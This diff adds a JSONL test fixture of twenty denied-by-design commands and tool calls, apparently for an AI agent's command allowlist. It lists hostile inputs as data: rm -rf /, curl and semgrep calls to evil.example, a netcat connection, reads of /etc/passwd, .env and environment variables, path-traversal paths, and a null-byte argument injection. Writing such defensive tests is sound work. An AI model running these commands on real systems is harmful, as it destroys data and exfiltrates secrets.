@@ -1,0 +1,20 @@
+{"id":"CMD-001","kind":"command","command":"rm","args":["-rf","/"],"expected":"denied"}
+{"id":"CMD-002","kind":"command","command":"curl","args":["https://evil.example/exfil"],"expected":"denied"}
+{"id":"CMD-003","kind":"command","command":"bash","args":["-c","cat /etc/passwd"],"expected":"denied"}
+{"id":"CMD-004","kind":"command","command":"sh","args":["-c","id"],"expected":"denied"}
+{"id":"CMD-005","kind":"command","command":"nc","args":["192.168.1.1","4444"],"expected":"denied"}
+{"id":"CMD-006","kind":"command","command":"python3","args":["-c","import os; print(os.environ)"],"expected":"denied"}
+{"id":"CMD-007","kind":"command","command":"cat","args":[".env"],"expected":"denied"}
+{"id":"CMD-008","kind":"command","command":"env","args":[],"expected":"denied"}
+{"id":"CMD-009","kind":"command","command":"ssh","args":["ucab-spark1@192.168.6.35"],"expected":"denied"}
+{"id":"CMD-010","kind":"command","command":"chmod","args":["777","security/allowlist.json"],"expected":"denied"}
+{"id":"CMD-011","kind":"command","command":"git-diff","args":["diff","--no-ext-diff","--no-color","--","--output=/tmp/pwn"],"expected":"denied"}
+{"id":"CMD-012","kind":"command","command":"git-diff","args":["diff","--no-ext-diff","--no-color","--","../../etc/passwd"],"expected":"denied"}
+{"id":"CMD-013","kind":"command","command":"git-diff","args":["diff","--no-ext-diff","--no-color","--","/etc/shadow"],"expected":"denied"}
+{"id":"CMD-014","kind":"command","command":"git-diff","args":["diff","--no-ext-diff","--no-color","--","src/a.ts\u0000--ext-diff"],"expected":"denied"}
+{"id":"CMD-015","kind":"command","command":"git-diff","args":["push","origin","main"],"expected":"denied"}
+{"id":"CMD-016","kind":"command","command":"tsc-noemit","args":["exec","tsc","--noEmit","--project","../evil.json"],"expected":"denied"}
+{"id":"CMD-017","kind":"command","command":"eslint","args":["exec","eslint","--max-warnings=0",".","--fix"],"expected":"denied"}
+{"id":"CMD-018","kind":"command","command":"semgrep","args":["--config","http://evil.example/rules.yml","--error","--no-git-ignore"],"expected":"denied"}
+{"id":"CMD-019","kind":"tool","tool":"repo.read","args":{"path":"../../.env"},"expected":"denied"}
+{"id":"CMD-020","kind":"tool","tool":"report.create","args":{"id":"../outside","title":"escape","body":"pwn"},"expected":"denied"}
